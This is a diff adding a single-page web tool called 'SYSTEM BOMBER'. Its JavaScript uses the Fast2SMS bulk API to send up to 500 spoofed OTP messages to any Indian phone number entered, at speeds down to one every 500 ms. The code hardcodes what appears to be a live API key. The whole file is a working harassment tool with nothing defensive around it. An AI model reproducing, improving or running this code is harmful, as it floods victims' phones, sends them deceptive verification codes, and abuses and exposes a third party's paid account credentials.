@@ -1,0 +1,450 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SYSTEM BOMBER</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #001100;
+            color: #00FF41;
+            font-family: 'Courier New', monospace;
+            min-height: 100vh;
+            overflow-x: hidden;
+            line-height: 1.4;
+        }
+
+        .matrix-bg {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+            opacity: 0.4;
+        }
+
+        .container {
+            max-width: 700px;
+            margin: 0 auto;
+            padding: 15px;
+        }
+
+        .header {
+            text-align: center;
+            padding: 20px 0;
+            margin-bottom: 20px;
+        }
+
+        .title {
+            font-size: 42px;
+            color: #00FF41;
+            text-shadow: 0 0 15px #00FF41;
+            letter-spacing: 2px;
+            margin-bottom: 5px;
+            font-weight: bold;
+        }
+
+        .subtitle {
+            font-size: 16px;
+            color: #008F11;
+        }
+
+        .input-section {
+            background: #000;
+            border: 1px solid #00FF41;
+            border-radius: 5px;
+            padding: 20px;
+            margin-bottom: 15px;
+        }
+
+        .phone-input {
+            width: 100%;
+            padding: 15px;
+            font-size: 20px;
+            background: #001100;
+            border: 1px solid #00FF41;
+            border-radius: 3px;
+            color: #00FF41;
+            text-align: center;
+            font-family: 'Courier New', monospace;
+            margin-bottom: 15px;
+        }
+
+        .phone-input:focus {
+            outline: none;
+            box-shadow: 0 0 10px #00FF41;
+        }
+
+        .counter {
+            text-align: center;
+            font-size: 24px;
+            color: #00FF41;
+            margin: 15px 0;
+        }
+
+        .bomb-btn {
+            width: 100%;
+            padding: 18px;
+            font-size: 22px;
+            background: #003300;
+            border: 1px solid #00FF41;
+            border-radius: 3px;
+            color: #00FF41;
+            cursor: pointer;
+            font-family: 'Courier New', monospace;
+            font-weight: bold;
+            margin: 10px 0;
+            transition: all 0.2s;
+        }
+
+        .bomb-btn:hover {
+            background: #004400;
+            box-shadow: 0 0 15px #00FF41;
+        }
+
+        .bomb-btn:disabled {
+            background: #002200;
+            color: #008F11;
+            cursor: not-allowed;
+        }
+
+        .status-box {
+            background: #000;
+            border: 1px solid #00FF41;
+            border-radius: 3px;
+            padding: 15px;
+            margin: 15px 0;
+            font-size: 16px;
+        }
+
+        .logs-box {
+            background: #000;
+            border: 1px solid #008F11;
+            border-radius: 3px;
+            padding: 15px;
+            height: 250px;
+            overflow-y: auto;
+            font-size: 14px;
+        }
+
+        .log-entry {
+            padding: 5px 0;
+            border-bottom: 1px solid #003300;
+            color: #00FF41;
+        }
+
+        .log-time {
+            color: #008F11;
+            margin-right: 8px;
+        }
+
+        .control-buttons {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+            margin: 15px 0;
+        }
+
+        .control-btn {
+            padding: 12px;
+            font-size: 14px;
+            background: #001100;
+            border: 1px solid #00FF41;
+            border-radius: 3px;
+            color: #00FF41;
+            cursor: pointer;
+            font-family: 'Courier New', monospace;
+        }
+
+        .control-btn:hover {
+            background: #002200;
+        }
+
+        .info-text {
+            text-align: center;
+            color: #008F11;
+            font-size: 12px;
+            margin-top: 10px;
+        }
+    </style>
+</head>
+<body>
+    <canvas class="matrix-bg" id="matrixBg"></canvas>
+    
+    <div class="container">
+        <div class="header">
+            <div class="title">𝗦𝗬𝗦𝗧𝗘𝗠 𝗕𝗢𝗠𝗕𝗘𝗥</div>
+            <div class="subtitle">FAST2SMS API v2.0</div>
+        </div>
+
+        <div class="input-section">
+            <input 
+                type="tel" 
+                class="phone-input" 
+                id="phoneInput"
+                placeholder="91XXXXXXXXXX"
+                maxlength="12"
+            >
+            
+            <div class="counter">
+                COUNT: <span id="smsCounter">0</span>/500
+            </div>
+
+            <button class="bomb-btn" id="bombButton" onclick="toggleBombing()">
+                START BOMBING
+            </button>
+
+            <div class="control-buttons">
+                <button class="control-btn" onclick="changeSpeed(3000)">SLOW</button>
+                <button class="control-btn" onclick="changeSpeed(2000)">NORMAL</button>
+                <button class="control-btn" onclick="changeSpeed(1000)">FAST</button>
+                <button class="control-btn" onclick="changeSpeed(500)">ULTRA</button>
+            </div>
+        </div>
+
+        <div class="status-box">
+            STATUS: <span id="statusText">READY</span>
+        </div>
+
+        <div class="logs-box" id="logsBox">
+            <div class="log-entry">
+                <span class="log-time">[00:00:00]</span> System initialized
+            </div>
+            <div class="log-entry">
+                <span class="log-time">[00:00:00]</span> API connected
+            </div>
+            <div class="log-entry">
+                <span class="log-time">[00:00:00]</span> Ready for operation
+            </div>
+        </div>
+
+        <div class="info-text">
+            Enter Indian number (91XXXXXXXXXX)
+        </div>
+    </div>
+
+    <script>
+        // Matrix Background
+        const canvas = document.getElementById('matrixBg');
+        const ctx = canvas.getContext('2d');
+
+        function resizeCanvas() {
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+        }
+        resizeCanvas();
+        window.addEventListener('resize', resizeCanvas);
+
+        const chars = '0123456789';
+        const charArray = chars.split('');
+        const fontSize = 12;
+        const columns = canvas.width / fontSize;
+
+        const drops = [];
+        for (let i = 0; i < columns; i++) {
+            drops[i] = Math.floor(Math.random() * -100);
+        }
+
+        function drawMatrix() {
+            ctx.fillStyle = 'rgba(0, 17, 0, 0.03)';
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            
+            ctx.font = fontSize + 'px "Courier New", monospace';
+            ctx.fillStyle = '#00FF41';
+            
+            for (let i = 0; i < drops.length; i++) {
+                const text = charArray[Math.floor(Math.random() * charArray.length)];
+                const x = i * fontSize;
+                const y = drops[i] * fontSize;
+                
+                ctx.fillText(text, x, y);
+                
+                if (y > canvas.height && Math.random() > 0.975) {
+                    drops[i] = 0;
+                }
+                
+                drops[i]++;
+            }
+        }
+
+        setInterval(drawMatrix, 40);
+
+        // SMS Bomber Logic
+        const phoneInput = document.getElementById('phoneInput');
+        const bombButton = document.getElementById('bombButton');
+        const smsCounter = document.getElementById('smsCounter');
+        const statusText = document.getElementById('statusText');
+        const logsBox = document.getElementById('logsBox');
+
+        let isBombing = false;
+        let smsSent = 0;
+        let bombingInterval;
+        let currentDelay = 2000;
+
+        // Fast2SMS Configuration
+        const FAST2SMS_API = {
+            url: 'https://www.fast2sms.com/dev/bulkV2',
+            apiKey: 'duw4ujAtfeXdNJApib7nRnXIfu4WsV2R65KrvsXJ33iOHyRjado2OVzfvYgh',
+            senderId: 'FSTSMS'
+        };
+
+        const MESSAGE_TEMPLATES = [
+            "Your OTP is {otp}",
+            "Code: {otp}",
+            "Verify: {otp}",
+            "OTP: {otp}",
+            "Security: {otp}"
+        ];
+
+        function generateOTP() {
+            return Math.floor(100000 + Math.random() * 900000).toString();
+        }
+
+        function getRandomMessage() {
+            const template = MESSAGE_TEMPLATES[Math.floor(Math.random() * MESSAGE_TEMPLATES.length)];
+            return template.replace('{otp}', generateOTP());
+        }
+
+        function addLog(message) {
+            const now = new Date();
+            const timeString = `[${now.getHours().toString().padStart(2, '0')}:${now.getMinutes().toString().padStart(2, '0')}:${now.getSeconds().toString().padStart(2, '0')}]`;
+            
+            const logEntry = document.createElement('div');
+            logEntry.className = 'log-entry';
+            logEntry.innerHTML = `<span class="log-time">${timeString}</span> ${message}`;
+            
+            logsBox.appendChild(logEntry);
+            logsBox.scrollTop = logsBox.scrollHeight;
+        }
+
+        function updateStatus(status) {
+            statusText.textContent = status;
+        }
+
+        function updateCounter() {
+            smsCounter.textContent = smsSent;
+        }
+
+        async function sendSMS(phoneNumber) {
+            try {
+                const message = getRandomMessage();
+                
+                const response = await fetch(FAST2SMS_API.url, {
+                    method: 'POST',
+                    headers: {
+                        'Authorization': FAST2SMS_API.apiKey,
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        route: 'otp',
+                        sender_id: FAST2SMS_API.senderId,
+                        message: message,
+                        language: 'english',
+                        flash: 0,
+                        numbers: phoneNumber
+                    })
+                });
+
+                const result = await response.json();
+                
+                if (result.return) {
+                    smsSent++;
+                    updateCounter();
+                    addLog(`SMS ${smsSent} sent`);
+                    return true;
+                } else {
+                    addLog(`Failed: ${result.message}`);
+                    return false;
+                }
+            } catch (error) {
+                addLog(`Error: ${error.message}`);
+                return false;
+            }
+        }
+
+        function startBombing() {
+            const phoneNumber = phoneInput.value.trim();
+            
+            if (!phoneNumber) {
+                addLog('Enter phone number');
+                return;
+            }
+
+            if (!/^91\d{10}$/.test(phoneNumber)) {
+                addLog('Invalid number format');
+                return;
+            }
+
+            bombingInterval = setInterval(async () => {
+                if (smsSent >= 500) {
+                    stopBombing();
+                    bombButton.textContent = 'COMPLETED';
+                    bombButton.disabled = true;
+                    updateStatus('COMPLETED 500 SMS');
+                    addLog('Mission complete - 500 SMS');
+                    return;
+                }
+
+                await sendSMS(phoneNumber);
+            }, currentDelay);
+        }
+
+        function stopBombing() {
+            clearInterval(bombingInterval);
+            isBombing = false;
+            bombButton.textContent = 'START BOMBING';
+            updateStatus('STOPPED');
+            addLog('Bombing stopped');
+        }
+
+        function toggleBombing() {
+            if (isBombing) {
+                stopBombing();
+            } else {
+                isBombing = true;
+                bombButton.textContent = 'STOP BOMBING';
+                updateStatus('BOMBING...');
+                addLog('Starting bombing...');
+                startBombing();
+            }
+        }
+
+        function changeSpeed(delay) {
+            currentDelay = delay;
+            
+            if (isBombing) {
+                stopBombing();
+                setTimeout(() => {
+                    isBombing = true;
+                    startBombing();
+                }, 100);
+            }
+            
+            addLog(`Speed: ${delay}ms`);
+        }
+
+        // Event Listeners
+        phoneInput.addEventListener('input', function(e) {
+            this.value = this.value.replace(/[^0-9]/g, '');
+        });
+
+        phoneInput.addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') {
+                toggleBombing();
+            }
+        });
+
+        // Initialize
+        window.addEventListener('load', function() {
+            phoneInput.focus();
+        });
+    </script>
+</body>
+</html>
